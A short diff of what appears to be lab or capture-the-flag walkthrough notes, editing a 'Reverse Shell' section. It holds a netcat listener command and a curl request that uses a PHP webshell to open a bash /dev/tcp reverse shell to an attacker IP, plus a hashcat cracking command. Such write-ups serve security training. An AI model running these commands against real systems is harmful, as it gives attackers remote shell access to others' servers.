@@ -182,13 +182,11 @@ hashcat -m 12100 -a 0 -w 3 -o pippincracked.txt hash.txt rockyoushort.txt
 
 ## Challenge: Reverse Shell (Apache User Context)
 ```bash
-# Kali — set up listener
+# On Kali set up listener
 nc -lvnp 4444
 
-# Trigger reverse shell via webshell
-curl "http://10.0.5.25/webdav/shell.php?cmd=bash+-c+'bash+-i+>%26+/dev/tcp/[KALI-IP]/4444+0>%261'"
+# Curl using webshell script
+curl "http://10.0.5.25/upload/dylwebshell.php?cmd=bash+-c+'bash+-i+>%26+/dev/tcp/10.0.17.29/4444+0>%261'"
 ```
-
-You'll receive an interactive shell running as `www-data`.
 
 ---
